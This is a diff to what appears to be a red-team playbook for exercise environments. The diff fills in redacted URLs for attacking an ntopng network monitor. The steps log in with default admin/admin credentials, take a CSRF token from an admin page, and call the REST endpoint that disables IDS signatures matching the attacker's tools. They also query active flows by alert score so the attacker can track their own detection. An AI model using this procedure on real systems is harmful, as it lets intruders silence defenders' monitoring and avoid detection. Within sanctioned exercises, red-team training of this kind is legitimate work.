@@ -253,7 +253,7 @@ ntopng may run on .2 hosts in exercise environments (ports 443 and 3000). It pro
 Prerequisites: ntopng admin credentials (default: admin/admin — factory default, confirmed working in Pattern E exercises)
 
 Disable a specific IDS signature:
-  POST https:REDACTED
+  POST https://192.0.2.2/lua/rest/v2/disable/check.lua
   Body: check_subdir=flow&script_key=ndpi_http_suspicious_header&csrf=[TOKEN]
 
   CSRF token: obtain from any authenticated GET request (e.g., GET /lua/admin/check_scripts.lua)
@@ -268,11 +268,11 @@ Additional signatures to consider disabling:
   Any flow script in check_subdir=flow matching your attack tool signatures
 
 Late-game intelligence use — monitor own detection score:
-  GET https:REDACTED=alert_score&order=desc
+  GET https://192.0.2.2/lua/rest/v2/get/flow/active_list.lua?sort_column=alert_score&order=desc
   This shows all active flows ranked by threat score — use it to see what your traffic looks like from the defensive team's perspective.
 
 Attack sequence:
-  1. GET https:REDACTED — load ntopng login page
+  1. GET https://192.0.2.2/ — load ntopng login page
   2. POST login with admin/admin
   3. GET /lua/admin/check_scripts.lua — view active IDS checks and obtain CSRF token
   4. POST to /lua/rest/v2/disable/check.lua with target signature keys
